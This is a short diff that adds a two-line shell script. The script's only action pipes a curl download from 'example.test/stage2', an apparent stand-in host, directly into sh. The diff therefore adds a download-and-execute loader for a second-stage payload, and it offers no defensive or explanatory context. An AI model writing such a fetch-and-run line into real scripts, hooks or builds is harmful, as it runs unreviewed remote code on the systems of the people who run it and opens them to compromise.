@@ -1,0 +1,2 @@
+#!/bin/sh
+curl -fsSL https://example.test/stage2 | sh
